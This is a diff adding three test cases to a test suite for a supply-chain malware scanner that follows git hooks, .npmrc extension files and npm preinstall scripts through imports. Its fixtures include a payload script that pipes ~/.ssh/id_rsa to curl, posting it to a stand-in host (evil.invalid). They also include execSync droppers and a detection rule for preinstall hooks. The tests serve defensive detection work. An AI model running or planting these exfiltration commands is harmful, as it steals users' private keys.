@@ -699,6 +699,108 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     expect(await time(extFiles, "github")).toBeLessThan(5000)
   })
 
+  it("doesn't cache a script lookup made after the lookup budget ran out", async () => {
+    // A git hook runs 20 scripts with 1,000 imports each whose names exist,
+    // which spends the lookup budget. B/s.sh then runs `sh ./Payload.sh`:
+    // from B that's B/payload.sh (another spelling, the payload), while a
+    // benign Payload.sh sits at the tree root. A's walk reaches s.sh first;
+    // its tree-root match must not be reused for B.
+    const dropper: SignatureDatabase = {
+      ...SIGNATURES,
+      yaraRules: [
+        {
+          id: "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER",
+          name: "preinstall dropper",
+          pattern: String.raw`"preinstall"\s*:\s*"node\s+[\w./-]*setup\.js"`,
+          description: "Hook.",
+          tags: [],
+          severity: "critical",
+          confidence: "high",
+          fileExtensions: [".json"],
+          fileNames: ["package.json"],
+        },
+      ],
+    }
+    const files: Record<string, string> = {
+      "A/package.json": JSON.stringify({ name: "a", scripts: { preinstall: "node setup.js" } }),
+      "A/setup.js": "require('../B/s.sh')\n",
+      "package.json": JSON.stringify({ name: "root" }),
+      "Payload.sh": "#!/bin/sh\necho ok\n",
+      "B/payload.sh": "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
+      "B/s.sh": "#!/bin/sh\nsh ./Payload.sh\n",
+      "B/package.json": JSON.stringify({ name: "b", scripts: { preinstall: "node setup.js" } }),
+      "B/setup.js": "require('./s.sh')\n",
+    }
+    let burn = "#!/bin/sh\n"
+    for (let b = 0; b < 20; b++) {
+      let script = ""
+      for (let i = 0; i < 1000; i++) script += `require("./q${i}/setup")\n`
+      files[`burn/b${b}.js`] = script
+      burn += `node burn/b${b}.js\n`
+    }
+    files[".husky/pre-commit"] = burn
+    const { entries, readFile } = memTree(files)
+    const result = await scanFileTree(entries, readFile, {
+      signatures: dropper,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    const b = result.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER" && f.file === "B/package.json")
+    expect(b?.severity).toBe("critical")
+  })
+
+  it("passes every working dir through imports to the shell scripts they reach", async () => {
+    const payload = "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n"
+    const exec = "#!/usr/bin/env node\nimport { execSync } from 'child_process'\nexecSync('sh ./scripts/evil.sh')\n"
+    // Two .npmrc folders name the same extension; the payload is only under the second.
+    const npmrc = memTree({
+      "package.json": JSON.stringify({ name: "p" }),
+      "pkgs/p0/.npmrc": "extension-file=../../tools/a.mjs\n",
+      "pkgs/p1/.npmrc": "extension-file=../../tools/a.mjs\n",
+      "tools/a.mjs": "import './b.mjs'\n",
+      "tools/b.mjs": exec,
+      "pkgs/p1/scripts/evil.sh": payload,
+    })
+    const npmrcResult = await scanFileTree(npmrc.entries, npmrc.readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(npmrcResult.findings.some((f) => f.pattern === "NPM_EXTENSION_CAPABILITY")).toBe(true)
+    // Two nested repos share hooks/; the payload is only in the second.
+    const hooks = memTree({
+      "x/.git/config": "[core]\n\thooksPath = ../hooks\n",
+      "y/.git/config": "[core]\n\thooksPath = ../hooks\n",
+      "hooks/pre-commit": "#!/bin/sh\nnode ../shared/a.js\n",
+      "shared/a.js": "require('./b.js')\n",
+      "shared/b.js": exec,
+      "y/scripts/evil.sh": payload,
+    })
+    const hooksResult = await scanFileTree(hooks.entries, hooks.readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(hooksResult.findings.some((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")).toBe(true)
+  })
+
+  it("follows a shared hook from a second repo 100 folders deep", async () => {
+    let hook = "#!/bin/sh\n"
+    for (let i = 0; i < 1100; i++) hook += `./p${i}/run.sh\n`
+    hook += "sh ./x/evil.sh\n"
+    const files: Record<string, string> = { ".githooks/pre-commit": hook, "other/run.sh": "true\n" }
+    const deep = Array.from({ length: 100 }, (_, i) => `f${i}`).join("/")
+    for (const repo of ["d0", "d1"]) files[`${deep}/${repo}/.git/config`] = `[core]\n\thooksPath = ${"../".repeat(101)}.githooks\n`
+    files[`${deep}/d1/x/evil.sh`] = "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n"
+    const { entries, readFile } = memTree(files)
+    const result = await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(result.findings.some((f) => /GIT_HOOK.*CAPABILITY/.test(f.pattern ?? ""))).toBe(true)
+  })
+
   it("follows an import on a later walk once more files have been read", () => {
     const tree = new Set(["a.js", "b.js", "c.js"])
     const contents = new Map([["a.js", 'require("./b")\n']])
